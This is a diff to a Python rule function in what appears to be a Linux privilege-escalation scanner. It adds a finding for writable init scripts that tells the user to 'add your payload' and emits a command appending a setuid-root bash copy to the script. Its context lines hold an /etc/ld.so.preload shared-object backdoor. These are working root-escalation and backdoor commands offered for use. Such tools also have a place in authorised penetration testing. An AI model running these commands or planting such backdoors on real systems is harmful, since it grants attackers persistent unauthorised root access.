@@ -265,7 +265,13 @@ def rule_writable(ev: dict) -> list[Finding]:
                           "void _init(){setuid(0);system(\"cp /bin/bash /tmp/rootbash;chmod 4755 /tmp/rootbash\");}\nEOF",
                           "gcc -fPIC -shared -nostartfiles -o /tmp/x.so /tmp/x.c",
                           "echo /tmp/x.so >> /etc/ld.so.preload", "# wait for a root process, then: /tmp/rootbash -p"]))
-        elif "/systemd/" in p or p.endswith((".service", ".timer")):
+        elif p.startswith(("/etc/init.d/", "/etc/rc.local")):
+            out.append(Finding(
+                id=f"writable-init-{_basename(p)}", title=f"writable init script {p} -> root at boot/restart",
+                severity="high", confidence="likely",
+                summary=f"{p} runs as root when the service restarts or the box boots; add your payload.",
+                commands=[f"echo 'cp /bin/bash /tmp/rootbash; chmod 4755 /tmp/rootbash' >> {p}"]))
+        elif "/systemd/" in p or p.endswith((".service", ".timer", ".socket", ".path", ".mount")):
             out.append(Finding(
                 id=f"writable-unit-{_basename(p)}", title=f"writable systemd unit {p} -> root",
                 severity="high", confidence="likely",
